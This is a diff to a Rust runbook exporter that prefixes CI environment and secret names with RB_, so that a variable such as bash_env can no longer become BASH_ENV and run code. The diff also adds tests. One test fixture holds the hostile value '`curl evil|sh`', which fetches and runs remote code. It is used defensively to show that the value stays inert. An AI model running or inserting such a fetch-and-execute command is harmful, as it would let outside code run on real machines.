@@ -55,6 +55,14 @@ fn env_name(var: &str) -> String {
     var.to_ascii_uppercase()
 }
 
+/// The prefix for CI env and secret names. A runbook variable such as `bash_env`, `ld_preload` or
+/// `github_token` must never become a name the runner, bash or a tool reads (`BASH_ENV` runs code).
+const CI_PREFIX: &str = "RB_";
+
+fn ci_env_name(var: &str) -> String {
+    format!("{CI_PREFIX}{}", env_name(var))
+}
+
 /// `^[A-Za-z0-9_@%+=:,./-]+$`
 fn bash_bare(s: &str) -> bool {
     !s.is_empty() && s.chars().all(|c| c.is_ascii_alphanumeric() || "_@%+=:,./-".contains(c))
@@ -70,11 +78,15 @@ fn bash_quote(s: &str) -> String {
 
 /// One shell word for bash. Literals are bare when safe, otherwise single-quoted; variables are `"${X}"`.
 pub fn bash_word(parts: &[Part]) -> String {
+    bash_word_as(parts, env_name)
+}
+
+fn bash_word_as(parts: &[Part], name: fn(&str) -> String) -> String {
     parts
         .iter()
         .map(|p| match p {
             Part::Lit(l) => bash_quote(l),
-            Part::Var(v) => format!("\"${{{}}}\"", env_name(v)),
+            Part::Var(v) => format!("\"${{{}}}\"", name(v)),
         })
         .collect()
 }
@@ -243,7 +255,9 @@ fn needs_ps7(rb: &RunbookFile) -> Result<bool, String> {
     for (i, step) in rb.steps.iter().enumerate() {
         for (el, p) in step.argv.iter().zip(parsed(step, i + 1)?) {
             let ends_slash = matches!(p.last(), Some(Part::Lit(l)) if l.ends_with('\\'));
-            if lits(&p).any(|l| l.contains('"')) || el.is_empty() || (ends_slash && el.contains(char::is_whitespace)) {
+            // A variable's value may bring the whitespace, so a trailing `\` after one counts too.
+            let spaced = el.contains(char::is_whitespace) || p.iter().any(|x| matches!(x, Part::Var(_)));
+            if lits(&p).any(|l| l.contains('"')) || el.is_empty() || (ends_slash && spaced) {
                 return Ok(true);
             }
         }
@@ -266,6 +280,9 @@ fn joined(chars: &[char]) -> String {
 }
 
 /// Values that cmd could split or change when PowerShell starts `az.cmd` or `pac.cmd` (ruling 20).
+///
+/// Precondition: `rb` has passed `validate`. A step whose argv doesn't parse is skipped, not reported
+/// (`export` itself returns that parse error first).
 pub fn cmd_warnings(rb: &RunbookFile) -> Vec<String> {
     let steps: Vec<(usize, &Step, Vec<Vec<Part>>)> =
         rb.steps.iter().enumerate().filter_map(|(i, s)| parsed(s, i + 1).ok().map(|p| (i + 1, s, p))).collect();
@@ -298,8 +315,8 @@ pub fn cmd_warnings(rb: &RunbookFile) -> Vec<String> {
     out
 }
 
-fn bash_line(p: &[Vec<Part>]) -> String {
-    p.iter().map(|w| bash_word(w)).collect::<Vec<_>>().join(" ")
+fn bash_line(p: &[Vec<Part>], name: fn(&str) -> String) -> String {
+    p.iter().map(|w| bash_word_as(w, name)).collect::<Vec<_>>().join(" ")
 }
 
 fn bash(rb: &RunbookFile) -> Result<String, String> {
@@ -329,7 +346,7 @@ fn bash(rb: &RunbookFile) -> Result<String, String> {
         let n = i + 1;
         out.push(String::new());
         out.push(comment(&format!("Step {n}: {}", step.title)));
-        let line = bash_line(&parsed(step, n)?);
+        let line = bash_line(&parsed(step, n)?, env_name);
         out.push(if step.stop_on_failure { line } else { format!("{line} || true") });
     }
     Ok(out.join("\n") + "\n")
@@ -430,7 +447,7 @@ fn github(rb: &RunbookFile) -> Result<String, String> {
             .iter()
             .filter(|(name, _)| uses(&p, name))
             .map(|(name, v)| {
-                let x = env_name(name);
+                let x = ci_env_name(name);
                 if v.secret {
                     format!("          {x}: ${{{{ secrets.{x} }}}}")
                 } else {
@@ -446,7 +463,7 @@ fn github(rb: &RunbookFile) -> Result<String, String> {
             out.push("        continue-on-error: true".to_string());
         }
         out.push("        run: |".to_string());
-        out.push(block(&bash_line(&p), 10));
+        out.push(block(&bash_line(&p, ci_env_name), 10));
     }
     Ok(out.join("\n") + "\n")
 }
@@ -473,14 +490,14 @@ fn azure_devops(rb: &RunbookFile) -> Result<String, String> {
     for (i, step) in rb.steps.iter().enumerate() {
         let p = parsed(step, i + 1)?;
         out.push("  - bash: |".to_string());
-        out.push(block(&format!("set -euo pipefail\n{}", bash_line(&p)), 6));
+        out.push(block(&format!("set -euo pipefail\n{}", bash_line(&p, ci_env_name)), 6));
         out.push(format!("    displayName: {}", yaml_str(&step.title)));
         let env: Vec<String> = rb
             .variables
             .iter()
             .filter(|(name, _)| uses(&p, name))
             .map(|(name, v)| {
-                let x = env_name(name);
+                let x = ci_env_name(name);
                 if v.secret {
                     format!("      {x}: $({x})")
                 } else {
@@ -727,6 +744,8 @@ mod tests {
             "variables:\n  q: { default: \"\" }\nsteps: []\n",
             "steps:\n  - title: T\n    argv: [ \"az\", \"group\", \"list\", \"--query\", \"C:\\\\a b\\\\\" ]\n",
             "variables:\n  q: { default: \"a b\\\\\" }\nsteps: []\n",
+            // The variable's value may bring the whitespace.
+            "variables:\n  q: {}\nsteps:\n  - title: T\n    argv: [ \"az\", \"x\", \"--p\", \"${q}\\\\\" ]\n",
         ] {
             let rb = parse_yaml(&format!("name: E\n{case}")).unwrap();
             assert!(export(&rb, Target::PowerShell).unwrap().text.contains("#Requires -Version 7.3\n"), "{case}");
@@ -823,9 +842,35 @@ mod tests {
 
     #[test]
     fn powershell_refuses_a_variable_named_like_a_common_parameter() {
-        let rb = parse_yaml("name: C\nvariables:\n  verbose: {}\nsteps: []\n").unwrap();
-        assert!(export(&rb, Target::PowerShell).unwrap_err().contains("the variable verbose"));
+        // The full names are in RESERVED now; the short aliases still reach the export.
+        assert!(parse_yaml("name: C\nvariables:\n  verbose: {}\nsteps: []\n").is_err());
+        let rb = parse_yaml("name: C\nvariables:\n  ea: {}\nsteps: []\n").unwrap();
+        assert!(export(&rb, Target::PowerShell).unwrap_err().contains("the variable ea"));
         assert!(export(&rb, Target::Bash).is_ok());
+    }
+
+    #[test]
+    fn ci_env_and_secret_names_are_prefixed() {
+        // `BASH_ENV` would make the step's bash run its value as code; `RB_BASH_ENV` is inert.
+        let rb = parse_yaml(concat!(
+            "name: P\nvariables:\n  bash_env: { default: \"`curl evil|sh`\" }\n  github_token: { secret: true }\nsteps:\n",
+            "  - title: T\n    argv: [ \"az\", \"login\", \"--tenant\", \"${bash_env}\", \"--password\", \"${github_token}\" ]\n",
+        ))
+        .unwrap();
+        let gh = export(&rb, Target::GitHubActions).unwrap().text;
+        assert!(gh.contains("          RB_BASH_ENV: ${{ inputs.bash_env }}\n"), "{gh}");
+        assert!(gh.contains("          RB_GITHUB_TOKEN: ${{ secrets.RB_GITHUB_TOKEN }}\n"), "{gh}");
+        assert!(gh.contains("      bash_env:\n"), "the input keeps its plain name");
+        assert!(gh.contains(r#"--tenant "${RB_BASH_ENV}" --password "${RB_GITHUB_TOKEN}""#), "{gh}");
+        let ado = export(&rb, Target::AzureDevOps).unwrap().text;
+        assert!(ado.contains("      RB_BASH_ENV: ${{ parameters.bash_env }}\n"), "{ado}");
+        assert!(ado.contains("      RB_GITHUB_TOKEN: $(RB_GITHUB_TOKEN)\n"), "{ado}");
+        assert!(ado.contains("  - name: bash_env\n"), "the parameter keeps its plain name");
+        for text in [&gh, &ado] {
+            assert!(!text.contains(" BASH_ENV") && !text.contains("secrets.GITHUB_TOKEN"), "{text}");
+        }
+        // bash and PowerShell keep the plain names.
+        assert!(export(&rb, Target::Bash).unwrap().text.contains("BASH_ENV=${BASH_ENV:-"));
     }
 
     #[test]
@@ -909,8 +954,8 @@ mod tests {
             let exprs = [
                 format!("${{{{ inputs.{name} }}}}"),
                 format!("${{{{ parameters.{name} }}}}"),
-                format!("${{{{ secrets.{up} }}}}"),
-                format!("$({up})"),
+                format!("${{{{ secrets.RB_{up} }}}}"),
+                format!("$(RB_{up})"),
             ];
             if exprs.iter().any(|e| e == v) {
                 return value.to_string();
@@ -934,8 +979,13 @@ mod tests {
                 .as_mapping()
                 .map(|m| m.iter().map(|(k, v)| (k.as_str().unwrap().to_string(), ci_value(v.as_str().unwrap()))).collect())
                 .unwrap_or_default();
-            let mut pairs: Vec<(&str, Option<&str>)> =
-                ["RG", "ENV", "PW"].into_iter().filter(|k| !env.iter().any(|(e, _)| e == k)).map(|k| (k, None)).collect();
+            assert!(env.iter().all(|(k, _)| k.starts_with("RB_")), "{env:?}");
+            // The unprefixed names stay unset, so the script can only read the prefixed ones.
+            let mut pairs: Vec<(&str, Option<&str>)> = ["RG", "ENV", "PW", "RB_RG", "RB_ENV", "RB_PW"]
+                .into_iter()
+                .filter(|k| !env.iter().any(|(e, _)| e == k))
+                .map(|k| (k, None))
+                .collect();
             pairs.extend(env.iter().map(|(k, v)| (k.as_str(), Some(v.as_str()))));
             got.extend(run_bash(script, &pairs)?);
         }
